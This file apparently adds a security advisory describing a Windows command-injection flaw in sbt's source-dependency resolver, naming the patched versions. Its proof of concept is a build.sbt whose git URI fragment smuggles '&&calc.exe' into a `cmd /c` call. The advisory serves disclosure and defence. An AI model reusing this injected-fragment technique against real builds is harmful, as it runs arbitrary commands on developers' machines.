@@ -1,0 +1,37 @@
+sbt: Source dependency feature (via crafted VCS URL) leads to arbitrary code execution on Windows
+
+### Summary
+On Windows, sbt uses `Process("cmd", "/c", ...)` to run VCS commands (git, hg, svn). The URI fragment (branch, tag, revision) is user-controlled via the build definition and passed to these commands without validation. Because `cmd /c` interprets `&`, `|`, and `;` as command separators, a malicious fragment can execute arbitrary commands.
+
+### Patched version
+
+Technically, sbt 1.12.7 is patched, but it has a bug that makes source dependency non-functional, so update to **sbt 1.12.8** or later instead.
+
+### Details
+- [Resolvers.scala L84–95](https://github.com/sbt/sbt/blob/dc90f160dfb563f46fd1a7b97945c381d15e2a6c/main/src/main/scala/sbt/Resolvers.scala#L84-L95) — git resolver passes `uri.getFragment()` to `run()` without sanitization
+- [Resolvers.scala L137–145](https://github.com/sbt/sbt/blob/dc90f160dfb563f46fd1a7b97945c381d15e2a6c/main/src/main/scala/sbt/Resolvers.scala#L137-L145) — `run()` uses `Process("cmd", "/c", ...)` on Windows, so `cmd` interprets `&&` as command separator
+
+### PoC
+```sh
+# build.properties
+# sbt.version=1.12.5  # Tested on those two versions of sbt
+sbt.version=2.0.0-RC9
+```
+
+```scala
+// build.sbt
+
+ThisBuild / scalaVersion := "2.12.19"
+
+lazy val root = project
+  .in(file("."))
+  .dependsOn(vulnerable)
+
+lazy val vulnerable = RootProject(
+  uri("https://github.com/sbt/io.git#develop%26%26calc.exe")
+)
+```
+
+### Impact
+
+Windows users are impacted. An attacker can execute arbitrary Windows commands if they control the dependency URI.
